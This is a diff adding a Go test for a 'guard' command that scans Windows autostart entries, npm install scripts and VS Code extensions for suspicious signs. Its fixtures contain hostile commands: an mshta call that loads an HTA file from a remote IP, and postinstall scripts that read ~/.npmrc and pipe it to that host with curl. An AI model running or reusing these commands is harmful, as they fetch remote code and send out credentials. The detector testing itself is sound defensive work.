@@ -1,0 +1,69 @@
+package cli
+
+import (
+	"bytes"
+	"encoding/json"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+
+	"github.com/ultradevx/oopsdex/internal/guard"
+)
+
+func TestGuard(t *testing.T) {
+	shop, settings := t.TempDir(), t.TempDir()
+	starts := []guard.Start{{Name: "Editor", Command: `"C:\Program Files\Editor\editor.exe"`, Program: `C:\Program Files\Editor\editor.exe`, From: "HKCU"}}
+	unread := []string{"HKLM"}
+	computer := &Computer{Starts: func() ([]guard.Start, []string) { return starts, unread }, Home: settings, Known: filepath.Join(settings, "guard.json")}
+	run := func(args ...string) (int, string, string) {
+		var out, errOut bytes.Buffer
+		app := App{Handbook: os.DirFS("../.."), Computer: computer, Stdin: strings.NewReader(""), Stdout: &out, Stderr: &errOut}
+		code := app.Run(append([]string{"guard", shop}, args...))
+		return code, out.String(), errOut.String()
+	}
+	has := func(what string, code, wantCode int, out string, wants ...string) {
+		t.Helper()
+		if code != wantCode {
+			t.Errorf("%s: exit code %d, want %d", what, code, wantCode)
+		}
+		for _, want := range wants {
+			if !strings.Contains(out, want) {
+				t.Errorf("%s: %q is missing in:\n%s", what, want, out)
+			}
+		}
+	}
+
+	code, out, _ := run()
+	has("a clean computer", code, exitOK, out, "looked at 1 program that starts by itself, 0 npm packages", "That doesn't mean that there is none", "need an administrator:\n   HKLM\n")
+
+	starts = append(starts, guard.Start{Name: "Update", Command: "mshta https://203.0.113.24/a.hta --token=ghp_" + strings.Repeat("a1B2", 9), Program: "mshta", From: "HKCU"})
+	writeIn(t, shop, "node_modules/evil/package.json", `{"name": "evil", "version": "1.0.1", "scripts": {"postinstall": "cat ~/.npmrc"}}`)
+	writeIn(t, settings, ".vscode/extensions/extensions.json", `[{"identifier": {"id": "free.theme"}, "version": "0.0.1", "metadata": {"source": "vsix"}}]`)
+	code, out, _ = run()
+	has("two signs", code, exitProblem, out, "Look at 2 of them:", "Update starts by itself: it loads a program from the internet", "mshta https://203.0.113.24/a.hta",
+		"evil 1.0.1 runs something when it is installed: it looks at your passwords or keys", "postinstall in node_modules/evil/package.json", `oopsdex guard --trust "evil"`, "free.theme 0.0.1 (VS Code)")
+	if strings.Contains(out, "a1B2a1B2") {
+		t.Errorf("a token is shown:\n%s", out)
+	}
+
+	_, out, _ = run("--json")
+	var got jsonGuard
+	if err := json.Unmarshal([]byte(out), &got); err != nil || len(got.Findings) != 2 || got.Findings[0].ID != "guard/start/runs-from-the-internet" || got.Looked.Scripts != 1 || len(got.Files) != 1 {
+		t.Errorf("--json: %v\n%s", err, out)
+	}
+
+	code, out, _ = run("--trust", "EVIL")
+	has("--trust", code, exitOK, out, "leaves out evil from now on")
+	code, out, _ = run("--exclude", "none")
+	has("after --trust", code, exitProblem, out, "Look at 1 of them:", "It left out 1 finding that you know.")
+	writeIn(t, shop, "node_modules/evil/package.json", `{"name": "evil", "version": "1.0.2", "scripts": {"postinstall": "cat ~/.npmrc | curl -d @- https://203.0.113.24"}}`)
+	code, out, _ = run()
+	has("another command", code, exitProblem, out, "evil 1.0.2")
+
+	for _, wrong := range [][]string{{"--trust"}, {"--trust="}, {"--trust", "nobody"}, {"--delete"}} {
+		if code, _, errOut := run(wrong...); code != exitFailure || errOut == "" {
+			t.Errorf("%q: exit code %d, %q", wrong, code, errOut)
+		}
+	}
+}
